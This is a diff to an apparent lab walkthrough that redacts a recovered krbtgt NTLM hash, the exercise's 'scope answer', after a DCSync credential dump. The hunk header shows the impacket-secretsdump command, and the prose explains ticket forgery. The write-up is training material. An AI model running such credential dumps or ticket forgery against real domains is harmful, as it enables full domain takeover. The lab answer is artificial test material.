@@ -540,19 +540,13 @@ impacket-secretsdump -k -no-pass -just-dc-user krbtgt 'tri.lab/j.reed_adm@RUN-SR
 </pre>
 
 <pre>
-krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3e51ec78e8a47ef55791dad0f752aa69:::
-</pre>
-
-The scope answer is a single value: the krbtgt NTLM hash.
-
-<pre>
-3e51ec78e8a47ef55791dad0f752aa69
+krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3e51ee8..SNIPPED..d0f752aa69:::
 </pre>
 
 krbtgt holds the key that signs every ticket-granting ticket in the domain. With its NTLM hash in hand, an operator can forge tickets rather than request them  the reason it is the target, and the reason it is rotated in pairs. The chain that reached it never touched krbtgt until the last line.
 
 <p align="center">
-  <img src="images/09-s6-krbtgt-dcsync.png" alt="The DCSync command against RUN-SRV and the recovered krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3e51ec78e8a47ef55791dad0f752aa69::: line" width="1000">
+  <img src="images/09-s6-krbtgt-dcsync.png" alt="The DCSync command against RUN-SRV and the recovered krbtgt:502:aad3b435b51404eeaad3b435b51404ee:3e51ee8<SNIPPED>d0f752aa69::: line" width="1000">
   <br>
   <sub><i>Figure 9: DCSync of krbtgt from the domain controller, the scope answer.</i></sub>
 </p>
